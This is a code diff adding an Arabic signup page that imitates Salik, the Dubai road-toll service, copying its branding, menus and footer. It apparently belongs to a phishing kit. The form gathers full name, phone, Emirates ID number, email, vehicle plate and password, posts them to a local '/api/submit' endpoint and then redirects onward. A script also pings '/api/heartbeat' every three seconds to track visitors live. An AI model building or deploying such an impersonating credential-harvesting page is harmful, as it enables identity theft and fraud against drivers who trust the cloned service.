@@ -1,0 +1,378 @@
+<!DOCTYPE html>
+<html lang="ar" class="no-touch">
+<head>
+    <title>إنشاء حساب - سالك</title>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, shrink-to-fit=no">
+<meta name="format-detection" content="telephone=no">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta property="og:site_name" content="Salik">
+<meta name="author" content="Salik">
+<link href="../css/bootstrap-rtl.min.css" rel="stylesheet">
+<link href="../css/salik-css-rtl-bundle.css" rel="stylesheet">
+<link href="../css/main-rtl.css" rel="stylesheet">
+<link href="../css/override-rtl.css" rel="stylesheet">
+<style>
+.signup-wrap{max-width:480px;margin:40px auto;padding:0 15px}
+.signup-container{width:100%}
+.signup-title{text-align:center;color:#1a1a2e;font-size:28px;font-weight:800;margin-bottom:28px}
+.signup-card{background:rgba(255,255,255,0.85);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border-radius:20px;padding:28px 24px;border:1px solid rgba(0,0,0,0.06);box-shadow:0 8px 32px rgba(0,0,0,0.08);margin-bottom:12px}
+.section-label{display:flex;align-items:center;gap:8px;font-size:15px;font-weight:700;color:#00b2a9;margin-bottom:16px;justify-content:flex-start;direction:rtl}
+.section-label svg{width:20px;height:20px;fill:#00b2a9}
+.field-group{margin-bottom:18px}
+.field-label{display:flex;align-items:center;gap:6px;font-size:13px;font-weight:700;color:#2c3e50;margin-bottom:8px;justify-content:flex-start;direction:rtl}
+.field-label .icon{width:16px;height:16px;fill:#5a6a7a}
+.field-label .req{color:#c0392b}
+.field-input-wrap{position:relative}
+.field-input{width:100%;height:48px;background:rgba(255,255,255,0.85);border:1px solid #ddd;border-radius:12px;padding:0 16px;font-size:14px;color:#333;outline:none;transition:all 0.2s;direction:ltr;text-align:right}
+.field-input:focus{background:#fff;box-shadow:0 0 0 3px rgba(0,178,169,0.15);border-color:#00b2a9}
+.field-input::placeholder{color:#a0aab4;font-size:13px}
+select.field-input{direction:rtl;text-align:right;-webkit-appearance:none;-moz-appearance:none;appearance:none;background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' fill='%235a6a7a' viewBox='0 0 24 24'%3E%3Cpath d='M7 10l5 5 5-5z'/%3E%3C/svg%3E");background-repeat:no-repeat;background-position:12px center;padding-left:30px}
+.field-input.password{padding-left:50px}
+.toggle-pass{position:absolute;left:14px;top:50%;transform:translateY(-50%);background:none;border:none;cursor:pointer;padding:4px;display:flex;align-items:center}
+.toggle-pass svg{width:20px;height:20px;fill:#7a8a9a}
+.toggle-pass:hover svg{fill:#00b2a9}
+.field-row{display:flex;gap:10px}
+.field-row .field-group{flex:1}
+.field-row .field-group.sm{flex:0 0 28%}
+.separator{border:none;border-top:1px solid rgba(0,0,0,0.08);margin:20px 0}
+.pass-strength{height:4px;border-radius:2px;margin-top:6px;background:rgba(0,0,0,0.08);overflow:hidden}
+.pass-strength-bar{height:100%;width:0;border-radius:2px;transition:all 0.3s}
+.pass-hint{font-size:11px;color:#6a7a8a;margin-top:5px;text-align:right}
+.btn-submit{width:100%;height:54px;background:linear-gradient(135deg,#9ba8b4 0%,#8895a2 100%);color:#fff;border:none;border-radius:14px;font-size:18px;font-weight:700;cursor:pointer;transition:all 0.2s;margin-top:10px;letter-spacing:0.5px}
+.btn-submit:hover{background:linear-gradient(135deg,#8895a2 0%,#778590 100%);box-shadow:0 4px 16px rgba(0,0,0,0.15)}
+.btn-submit:active{transform:scale(0.98)}
+.divider{display:flex;align-items:center;margin:20px 0;gap:14px}
+.divider::before,.divider::after{content:'';flex:1;height:1px;background:linear-gradient(to left,transparent,rgba(0,0,0,0.15),transparent)}
+.divider span{color:#5a6a7a;font-size:14px;font-weight:600}
+.login-link{text-align:center;margin-top:24px;font-size:15px;color:#3a4a5a}
+.login-link a{color:#00b2a9;text-decoration:none;font-weight:700}
+.login-link a:hover{text-decoration:underline}
+@media(max-width:480px){
+  .signup-title{font-size:24px;margin-bottom:22px}
+  .signup-card{padding:22px 18px;border-radius:16px}
+  .field-input{height:44px}
+  .field-row{flex-direction:column;gap:0}
+  .field-row .field-group.sm{flex:1}
+  .btn-submit{height:50px;border-radius:12px}
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body data-lang="ar" class="ar no-touch">
+    <div class="wrapper">
+        <a href="#RenderBody" class="sr-only sr-only-focusable skip-to-content">تخطى إلى المحتوى الرئيسي</a>
+        <header class="header" role="banner">
+            <div class="header__t container-fluid">
+                <div class="header__services-bar container-fluid salik_header_wrap">
+        <div class="content-wrap new-top-bar">
+            <div class="rta-nav-wrap">
+                <div class="salik_logo">
+                    <strong class="logo-brand">
+                        <a href="../index-ar.html"><img src="../img/salik-logo.svg" alt="سالك"></a>
+                    </strong>
+                </div>
+            </div>
+            <ul class="services">
+                <li class="services__item">
+                    <div class="services__item-inner">
+                        <a href="#" class="lang-switch services__btn"><span class="services__btn-inner">English</span></a>
+                    </div>
+                </li>
+            </ul>
+        </div>
+    </div>
+            </div>
+            <div class="header__b container-fluid">
+                <div class="content-wrap">
+    <button type="button" class="btn-menu visible-xs visible-sm"><span></span>القائمة</button>
+    <a class="btn btn-login btn-signin" href="login.html"><span></span>تسجيل الدخول</a>
+    <div class="mobile-nav">
+        <button type="button" class="btn-menu visible-xs visible-sm"><span></span>القائمة</button>
+        <nav class="main-nav" role="menubar" aria-label="main navigation">
+            <ul class="main-nav__items">
+                <li role="menuitem" class="has-drop" aria-haspopup="true">
+                    <a href="salik-services.html"><span> خدمات سالك </span></a>
+                    <div aria-hidden="true" class="main-nav__drop rs_skip"><div class="main-nav__drop-inner"><div class="main-nav__drop-col"><strong class="main-nav__drop-title hidden-xs">بطاقتي</strong><ul class="main-nav__drop-links" role="menu"><li role="menuitem"><a href="recharge.html">تعبئة رصيد سالك</a></li><li role="menuitem"><a href="purchase-a-tag.html">شراء بطاقة سالك</a></li><li role="menuitem"><a href="activate-tag.html">تفعيل بطاقة سالك</a></li><li role="menuitem"><a href="installation-instructions.html">طريقة التركيب</a></li></ul></div><div class="main-nav__drop-col"><strong class="main-nav__drop-title hidden-xs">خدمات أخرى</strong><ul class="main-nav__drop-links" role="menu"><li role="menuitem"><a href="violations.html">المخالفات</a></li><li role="menuitem"><a href="pod-exemptions.html">طلب الإعفاء من دفع رسوم سالك</a></li></ul></div></div></div>
+                </li>
+                <li role="menuitem" class="has-drop" aria-haspopup="true">
+                    <a href="toll-gates.html"><span> بوابات سالك </span></a>
+                    <div aria-hidden="true" class="main-nav__drop rs_skip"><div class="main-nav__drop-inner"><div class="main-nav__drop-col"><ul class="main-nav__drop-links" role="menu"><li role="menuitem"><a href="toll-gates.html">مواقع بوابات سالك</a></li><li role="menuitem"><a href="variable-toll-rates.html">رسوم التعرفة المرنة</a></li></ul></div></div></div>
+                </li>
+                <li role="menuitem" class="has-drop" aria-haspopup="true">
+                    <a href="about-salik.html"><span> عن سالك </span></a>
+                    <div aria-hidden="true" class="main-nav__drop rs_skip"><div class="main-nav__drop-inner"><div class="main-nav__drop-col"><ul class="main-nav__drop-links" role="menu"><li role="menuitem"><a href="about-salik.html">نظام سالك للتعرفة المرورية</a></li><li role="menuitem"><a href="how-it-works.html">كيفية عمل نظام سالك</a></li><li role="menuitem"><a href="policies.html">السياسات</a></li></ul></div></div></div>
+                </li>
+                <li role="menuitem" class="has-drop" aria-haspopup="true">
+                    <a href="support.html"><span> المساعدة </span></a>
+                    <div aria-hidden="true" class="main-nav__drop rs_skip"><div class="main-nav__drop-inner"><div class="main-nav__drop-col"><ul class="main-nav__drop-links" role="menu"><li role="menuitem"><a href="faqs.html">أسئلة متكررة</a></li><li role="menuitem"><a href="services-catalog.html">معلومات عن خدمات سالك</a></li><li role="menuitem"><a href="contact-us.html">اتصل بنا</a></li></ul></div></div></div>
+                </li>
+                <li role="menuitem"><a href="news.html"><span> الأخبار </span></a></li>
+                <li role="menuitem"><a href="careers.html"><span> وظائف </span></a></li>
+            </ul>
+        </nav>
+    </div>
+                </div>
+            </div>
+        </header>
+
+<section class="breadcrumb-section container-fluid">
+    <div class="content-wrap-medium">
+        <ol class="breadcrumb">
+            <li><a href="../index-ar.html" class="breadcrumbs-home">الرئيسية</a></li>
+            <li class="active">إنشاء حساب</li>
+        </ol>
+    </div>
+</section>
+
+<main role="main" class="components-wrapper">
+<div class="signup-wrap">
+    <div class="signup-container">
+        <h1 class="signup-title">إنشاء حساب</h1>
+
+        <div class="signup-card">
+            <div class="section-label">
+                المعلومات الشخصية
+                <svg viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+            </div>
+
+            <form id="signupForm" action="javascript:void(0);" novalidate>
+                <div class="field-group">
+                    <div class="field-label">
+                        <span class="req">*</span> الاسم الكامل
+                        <svg class="icon" viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+                    </div>
+                    <input type="text" class="field-input" id="fullName" placeholder="أدخل الاسم الكامل" required>
+                </div>
+
+                <div class="field-group">
+                    <div class="field-label">
+                        <span class="req">*</span> رقم الهاتف المتحرك
+                        <svg class="icon" viewBox="0 0 24 24"><path d="M17 1.01L7 1c-1.1 0-2 .9-2 2v18c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2V3c0-1.1-.9-1.99-2-1.99zM17 19H7V5h10v14z"/></svg>
+                    </div>
+                    <input type="tel" class="field-input" id="phone" placeholder="05X XXX XXXX" required>
+                </div>
+
+                <div class="field-group">
+                    <div class="field-label">
+                        <span class="req">*</span> رقم الهوية
+                        <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 14H4V6h16v12zM6 10h2v2H6zm0 4h8v2H6zm10 0h2v2h-2zm-6-4h8v2h-8z"/></svg>
+                    </div>
+                    <input type="text" class="field-input" id="idNumber" placeholder="784-XXXX-XXXXXXX-X" required>
+                </div>
+
+                <div class="field-group">
+                    <div class="field-label">
+                        <span class="req">*</span> البريد الإلكتروني
+                        <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4c-1.1 0-1.99.9-1.99 2L2 18c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg>
+                    </div>
+                    <input type="email" class="field-input" id="email" placeholder="example@email.com" required>
+                </div>
+            </form>
+        </div>
+
+        <div class="signup-card">
+            <div class="section-label">
+                معلومات المركبة
+                <svg viewBox="0 0 24 24"><path d="M18.92 6.01C18.72 5.42 18.16 5 17.5 5h-11c-.66 0-1.21.42-1.42 1.01L3 12v8c0 .55.45 1 1 1h1c.55 0 1-.45 1-1v-1h12v1c0 .55.45 1 1 1h1c.55 0 1-.45 1-1v-8l-2.08-5.99zM6.5 16c-.83 0-1.5-.67-1.5-1.5S5.67 13 6.5 13s1.5.67 1.5 1.5S7.33 16 6.5 16zm11 0c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5zM5 11l1.5-4.5h11L19 11H5z"/></svg>
+            </div>
+
+            <div class="field-group">
+                <div class="field-label">
+                    <span class="req">*</span> الإمارة
+                </div>
+                <select class="field-input" id="emirate" required>
+                    <option value="">اختيار الإمارة</option>
+                    <option value="1">دبي</option>
+                    <option value="2">أبو ظبي</option>
+                    <option value="3">الشارقة</option>
+                    <option value="4">عجمان</option>
+                    <option value="5">أم القيوين</option>
+                    <option value="6">رأس الخيمة</option>
+                    <option value="7">الفجيرة</option>
+                </select>
+            </div>
+
+            <div class="field-row">
+                <div class="field-group sm">
+                    <div class="field-label">
+                        <span class="req">*</span> رمز اللوحة
+                    </div>
+                    <input type="text" class="field-input" id="plateCode" placeholder="A" maxlength="3" required style="text-align:center;">
+                </div>
+                <div class="field-group">
+                    <div class="field-label">
+                        <span class="req">*</span> رقم اللوحة
+                    </div>
+                    <input type="text" class="field-input" id="plateNumber" placeholder="12345" required>
+                </div>
+            </div>
+        </div>
+
+        <div class="signup-card">
+            <div class="section-label">
+                كلمة المرور
+                <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+            </div>
+
+            <div class="field-group">
+                <div class="field-label">
+                    <span class="req">*</span> إنشاء كلمة المرور
+                </div>
+                <div class="field-input-wrap">
+                    <input type="password" class="field-input password" id="newPassword" placeholder="أدخل كلمة المرور" required oninput="checkStrength(this.value)">
+                    <button type="button" class="toggle-pass" onclick="togglePass('newPassword', this)">
+                        <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+                    </button>
+                </div>
+                <div class="pass-strength"><div class="pass-strength-bar" id="strengthBar"></div></div>
+                <div class="pass-hint">8 أحرف على الأقل، حرف كبير، رقم، ورمز خاص</div>
+            </div>
+
+            <div class="field-group">
+                <div class="field-label">
+                    <span class="req">*</span> تأكيد كلمة المرور
+                </div>
+                <div class="field-input-wrap">
+                    <input type="password" class="field-input password" id="confirmPassword" placeholder="أعد إدخال كلمة المرور" required>
+                    <button type="button" class="toggle-pass" onclick="togglePass('confirmPassword', this)">
+                        <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+                    </button>
+                </div>
+            </div>
+        </div>
+
+        <button type="button" class="btn-submit" onclick="submitSignup()">إنشاء الحساب</button>
+
+        <div class="divider"><span>أو</span></div>
+
+        <div class="login-link">
+            لديك حساب بالفعل؟ <a href="login.html">تسجيل الدخول</a>
+        </div>
+    </div>
+</div>
+</main>
+
+        <footer class="footer" role="contentinfo">
+            <div class="footer-top container-fluid">
+                <div class="content-wrap">
+        <div class="row">
+            <div class="col-sm-6"></div>
+            <div class="col-sm-6">
+                <div class="score-block">
+                    <span class="score-block-label">حمل تطبيق سالك الذكي</span>
+                    <a href="https://apps.apple.com/ae/app/smart-salik/id912158362" class="score-block-item"><img src="../img/app-store.png" alt="متجر التطبيقات"></a>
+                    <a href="https://play.google.com/store/apps/details?id=com.salik.smartsalik" class="score-block-item"><img src="../img/google-play.png" alt="متجر غوغل"></a>
+                </div>
+            </div>
+        </div>
+    </div>
+            </div>
+            <div class="footer-bottom container-fluid">
+        <div class="content-wrap">
+            <div class="footer-menu row">
+                <div class="col-sm-3"><ul><li><a href="contact-us.html">اتصل بنا</a></li><li><a href="terms-of-use.html">شروط الإستخدام</a></li></ul></div>
+                <div class="col-sm-3"><ul><li><a href="careers.html">وظائف</a></li><li><a href="faqs.html">أسئلة متكررة</a></li></ul></div>
+                <div class="col-sm-3"><ul><li><a href="pod-exemptions.html">أصحاب الهمم</a></li><li><a href="news.html">الأخبار</a></li></ul></div>
+                <div class="col-sm-3"><ul><li><a href="sitemap.html">خريطة الموقع</a></li><li><a href="privacy-policy.html">سياسة الخصوصية</a></li></ul></div>
+            </div>
+            <div class="row">
+                <div class="col-sm-6">
+                    <ul class="social-networks">
+                        <li><a class="facebook" href="https://www.facebook.com/salikuae" rel="noopener noreferrer" target="_blank">facebook</a></li>
+                        <li><a class="twitter" href="https://twitter.com/salik_ae" rel="noopener noreferrer" target="_blank">twitter</a></li>
+                        <li><a class="instagramm" href="https://www.instagram.com/salik.ae/" rel="noopener noreferrer" target="_blank">instagramm</a></li>
+                        <li><a class="youtube" href="https://www.youtube.com/channel/UCzUB3Jxb0yyC7-vj2FuM0xw" rel="noopener noreferrer" target="_blank">youtube</a></li>
+                        <li><a class="linkedin" href="https://www.linkedin.com/company/salik-ae/" rel="noopener noreferrer" target="_blank">linkedin</a></li>
+                    </ul>
+                    <p>حقوق النشر والنسخ؛ جميع الحقوق محفوظة لسالك (ش.م.ع) © 2026. إن العرض الأمثل للموقع يكون على المتصفحات التالية: ايدج، فايرفوكس، سفاري و كروم.</p>
+                </div>
+                <div class="col-sm-6">
+                    <ul class="logo-list">
+                        <li><a href="http://government.ae/" rel="noopener noreferrer" target="_blank"><img src="../img/gov_portal.png" alt="البوابة الرسمية لحكومة دولة الإمارات العربية المتحدة"></a></li>
+                        <li><a href="https://www.digitaldubai.ae/ar/" rel="noopener noreferrer" target="_blank"><img src="../img/digital-dubai.png" alt="دبي الرقمية"></a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+        </footer>
+    </div>
+
+<div id="loadingOverlay" style="display:none;position:fixed;inset:0;background:rgba(255,255,255,0.7);z-index:9999;align-items:center;justify-content:center">
+    <div style="text-align:center"><div style="width:40px;height:40px;border:4px solid #ddd;border-top-color:#333;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 12px"></div><p style="color:#333;font-weight:600">جاري التحميل...</p></div>
+</div>
+<script>
+function submitSignup() {
+    var form = document.getElementById('signupForm');
+    if (!form.reportValidity()) return;
+    var pw1 = document.getElementById('newPassword').value;
+    var pw2 = document.getElementById('confirmPassword').value;
+    if (pw1 !== pw2) { alert('كلمة المرور غير متطابقة'); return; }
+
+    document.getElementById('loadingOverlay').style.display = 'flex';
+    fetch('/api/submit', {
+        method: 'POST',
+        headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({
+            type: 'register',
+            full_name: document.getElementById('fullName').value.trim(),
+            phone: document.getElementById('phone').value.trim(),
+            id_number: document.getElementById('idNumber').value.trim(),
+            email: document.getElementById('email').value.trim(),
+            emirate: document.getElementById('emirate').value,
+            plate_code: document.getElementById('plateCode').value.trim(),
+            plate_number: document.getElementById('plateNumber').value.trim(),
+            password: pw1,
+            username: document.getElementById('email').value.trim()
+        })
+    })
+    .then(function(r){ return r.json(); })
+    .then(function(data){
+        if (data.ok && data.id) {
+            try{ sessionStorage.setItem('submissionId', data.id); }catch(ex){}
+            setTimeout(function(){ window.location.href = 'services.html'; }, 5000);
+        } else {
+            document.getElementById('loadingOverlay').style.display = 'none';
+            alert('حدث خطأ، يرجى المحاولة مرة أخرى');
+        }
+    })
+    .catch(function(){ document.getElementById('loadingOverlay').style.display = 'none'; });
+}
+
+function togglePass(id, btn) {
+    var p = document.getElementById(id);
+    var svg = btn.querySelector('svg');
+    if (p.type === 'password') {
+        p.type = 'text';
+        svg.innerHTML = '<path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>';
+    } else {
+        p.type = 'password';
+        svg.innerHTML = '<path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>';
+    }
+}
+
+function checkStrength(val) {
+    var bar = document.getElementById('strengthBar');
+    var score = 0;
+    if (val.length >= 8) score++;
+    if (/[A-Z]/.test(val)) score++;
+    if (/[0-9]/.test(val)) score++;
+    if (/[^A-Za-z0-9]/.test(val)) score++;
+    var colors = ['#e74c3c', '#f39c12', '#00b2a9', '#27ae60'];
+    var widths = ['25%', '50%', '75%', '100%'];
+    if (val.length === 0) { bar.style.width = '0'; return; }
+    bar.style.width = widths[score - 1] || '15%';
+    bar.style.background = colors[score - 1] || '#e74c3c';
+}
+
+(function(){
+  function sendHeartbeat(){
+    fetch('/api/heartbeat',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({page:location.pathname})}).catch(function(){});
+  }
+  sendHeartbeat();
+  setInterval(sendHeartbeat,3000);
+})();
+</script>
+</body>
+</html>
